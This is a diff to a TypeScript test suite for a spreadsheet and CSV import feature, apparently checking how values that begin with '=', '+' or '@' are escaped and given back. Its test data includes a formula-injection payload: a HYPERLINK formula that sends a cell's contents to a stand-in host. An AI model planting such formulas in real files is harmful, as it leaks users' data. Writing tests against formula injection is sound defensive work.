@@ -171,7 +171,9 @@ test('what others do between the check and the yes', async (t) => {
           const link = '=HYPERLINK("http://example.test/?"&A2,"open")';
           const page = await review([
             ['+1 555 0100', link, { n: '-5.25' }, 'Nobody At All, Twice'],
-            ['D-2', "'=kept", { e: '#N/A' }, null],
+            // One apostrophe before such a sign is the quoting of a file that
+            // was given back, so words that really begin with one have two.
+            ['D-2', "''=kept", { e: '#N/A' }, null],
             ['+1 555 0101', '@home', { e: '#N/A' }, null],
           ]);
           const { text } = w.givenBack(page.html);
@@ -222,6 +224,41 @@ test('what others do between the check and the yes', async (t) => {
                 row[column(LANTERN, 'name')],
               ]),
             [['+1 555 0102', link]],
+          );
+          // Somebody deleted the column of reasons first.
+          const without = [
+            ['Code', 'Name', 'Price'],
+            ["'+1 555 0103", "'@home", { n: '3' }],
+          ] as Cell[][];
+          const plain = await w.upload(LIST, workbook(sheet(without)));
+          await yes(
+            await w.settle(
+              LIST,
+              await w.postForm(LIST, { ...w.columnsOf(plain.html), ...CAD }),
+            ),
+          );
+          const csv = await w.upload(
+            LIST,
+            Buffer.from("Code,Name,Price\n'+1 555 0104,'@home,3\n"),
+            'to correct.csv',
+          );
+          await yes(
+            await w.settle(
+              LIST,
+              await w.postForm(LIST, { ...w.columnsOf(csv.html), ...CAD }),
+            ),
+          );
+          assert.deepEqual(
+            (await w.live(LANTERN))
+              .filter((row) =>
+                /010[34]$/u.test(String(row[column(LANTERN, 'code')])),
+              )
+              .map(
+                (row) =>
+                  `${String(row[column(LANTERN, 'code')])} ${String(row[column(LANTERN, 'name')])}`,
+              )
+              .sort(),
+            ['+1 555 0103 @home', '+1 555 0104 @home'],
           );
         },
       );
